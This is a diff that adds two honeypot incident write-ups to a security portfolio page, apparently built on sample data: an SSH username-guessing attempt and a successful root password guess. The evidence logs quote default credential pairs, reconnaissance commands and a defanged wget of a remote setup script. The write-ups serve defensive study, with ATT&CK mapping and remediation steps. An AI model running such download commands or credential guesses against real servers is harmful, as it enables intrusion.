@@ -28,10 +28,90 @@
 <main id="main">
 <section class="block">
   <div class="head"><h2>Investigations</h2><p>What the evidence shows, and what it doesn’t.</p></div>
-<div class="prose"><p>I haven’t published an investigation yet. Each one will answer the same six questions:</p>
-<ol><li><b>What happened?</b> A short timeline.</li><li><b>What’s the evidence?</b> The log lines that support it.</li>
-<li><b>What’s the verdict?</b> How serious it was, and why.</li><li><b>Which ATT&amp;CK technique fits?</b> And why that one.</li>
-<li><b>What should a defender do?</b> Practical steps for a real server.</li><li><b>What am I unsure of?</b> Gaps, and other explanations.</li></ol></div>
+<article class="case"><h2>Seven usernames in 23 seconds</h2><p class="small">2026-12-24 · Based on sample data</p><div class="prose"><h3>What happened</h3>
+<p>One address tried seven different usernames, once each. Every login was rejected, and it left after 25 seconds without running anything.</p>
+<h3>Evidence</h3>
+<p>The address was <code>198.51.100.x</code>. Times are UTC on 24 December 2026.</p>
+<pre tabindex="0"><code>23:10:56  ubuntu / ubuntu       rejected
+23:10:59  oracle / oracle       rejected
+23:11:02  postgres / postgres   rejected
+23:11:06  test / test           rejected
+23:11:10  git / 123456          rejected
+23:11:14  user / hidden         rejected
+23:11:19  hidden / hidden       rejected
+</code></pre>
+<p>Two rules raised alerts: brute force, and one source with many usernames.</p>
+<h3>Verdict</h3>
+<p><strong>True positive, low severity.</strong> The attempt was real, but nothing got in. The names are standard accounts for Linux, databases and Git, and the first four used the username as the password. That fits someone looking for accounts left on default settings, not an attack on a particular person.</p>
+<p>It would become <strong>high severity</strong> if any login from this source had worked.</p>
+<h3>ATT&amp;CK technique</h3>
+<p><strong>T1110.001 Password Guessing</strong> is the best fit. The rule itself is mapped to the broader <strong>T1110 Brute Force</strong>, because counting usernames doesn’t show which method was used.</p>
+<p><strong>T1110.003 Password Spraying</strong> looks similar but doesn’t fit well. Spraying tries one password, or a short list, across many accounts. Here the password changed with almost every username.</p>
+<h3>What a defender should do</h3>
+<ol>
+<li>Check whether any login from this source succeeded, on this server and others.</li>
+<li>Check that none of the visible accounts exist with a default password. <code>oracle</code>, <code>postgres</code> and <code>git</code> are worth checking first, because software installers can create them.</li>
+<li>Turn off SSH password logins.</li>
+<li>Limit repeated attempts by source, for example with fail2ban.</li>
+</ol>
+<p>Blocking this one address is reasonable, but it doesn’t fix the weakness.</p>
+<h3>What I’m unsure of</h3>
+<ul>
+<li><strong>What the hidden values were.</strong> Uncommon usernames and passwords are hidden to protect real people. If they were real leaked logins, T1110.004 Credential Stuffing would be possible.</li>
+<li><strong>Whether this was part of something bigger.</strong> A slow attack spread over many addresses wouldn’t trigger either rule, because both count by address.</li>
+<li><strong>Whether the source was scanning widely.</strong> One decoy can’t show what it did elsewhere.</li>
+</ul>
+</div></article>
+<article class="case"><h2>A guessed root password, then a download attempt</h2><p class="small">2026-12-24 · Based on sample data</p><div class="prose"><h3>What happened</h3>
+<p>One address tried six passwords for <code>root</code> in 11 seconds. The sixth worked. It then checked what kind of machine it was on and tried to download a script. The download failed, and the session ended 25 seconds after it began.</p>
+<h3>Evidence</h3>
+<p>The address was <code>203.0.113.x</code>. Times are UTC on 24 December 2026.</p>
+<pre tabindex="0"><code>03:12:09  root / 123456     rejected
+03:12:11  root / root       rejected
+03:12:13  root / 12345678   rejected
+03:12:15  root / qwerty     rejected
+03:12:17  root / hidden     rejected
+03:12:20  root / password   accepted
+03:12:22  uname -a
+03:12:25  cat /proc/cpuinfo | grep model
+03:12:31  wget hxxp://198[.]51[.]100[.]x/setup.sh
+03:12:32  download failed
+</code></pre>
+<p>Three rules raised alerts: brute force, login then commands, and attempted download.</p>
+<h3>Verdict</h3>
+<p><strong>True positive.</strong> This was a successful password guess followed by activity on the server, not someone mistyping a password. A person who forgot their password wouldn’t usually check the processor model and fetch a script within 12 seconds of getting in.</p>
+<p><strong>Impact here: none.</strong> The decoy has no real accounts or data, and it can’t reach the internet.</p>
+<p><strong>On a real server: high severity.</strong> The attacker would have had full control as <code>root</code>. It should be treated as compromised, even though this download failed.</p>
+<h3>ATT&amp;CK technique</h3>
+<ul>
+<li><strong>T1110.001 Password Guessing:</strong> several common passwords tried against one account.</li>
+<li><strong>T1059.004 Unix Shell:</strong> commands run after the login.</li>
+<li><strong>T1082 System Information Discovery:</strong> <code>uname -a</code> and the processor check. No rule detects this one. It was found by reading the session.</li>
+<li><strong>T1105 Ingress Tool Transfer:</strong> the <code>wget</code> command. It was an attempt only, because nothing was downloaded.</li>
+</ul>
+<h3>What a defender should do</h3>
+<p>Straight away:</p>
+<ol>
+<li>Take the server off the network, but keep it running if memory evidence is needed.</li>
+<li>Block the source address and the download address. This buys time, but attackers can change address.</li>
+<li>Search other servers for logins from the same source and connections to the same download address.</li>
+<li>Replace every password and key stored on the server, then rebuild it from a clean image.</li>
+</ol>
+<p>To prevent it:</p>
+<ol>
+<li>Turn off SSH password logins and use keys.</li>
+<li>Turn off direct <code>root</code> login.</li>
+<li>Allow SSH only from known addresses or through a VPN.</li>
+<li>Alert when a successful login follows several failures from the same source. That is more urgent than failures alone.</li>
+</ol>
+<h3>What I’m unsure of</h3>
+<ul>
+<li><strong>What the script does.</strong> It was never downloaded, so calling it malware would be a guess.</li>
+<li><strong>Whether a person or a program did this.</strong> The steady two-second gaps suggest a program, but don’t prove it.</li>
+<li><strong>Why it checked the processor.</strong> Attackers who mine cryptocurrency often do this, but it’s also a common first look around.</li>
+<li><strong>Who was responsible.</strong> The address could belong to another hacked machine.</li>
+</ul>
+</div></article>
 </section>
 </main>
 <footer class="end"><span>Built by Vu Luu</span><a href="https://github.com/vukhanh732/sentrynode">GitHub</a><a href="https://fielddesk-vu.onrender.com/">Fielddesk</a><a href="https://security-vu.netlify.app/">Portfolio</a></footer>
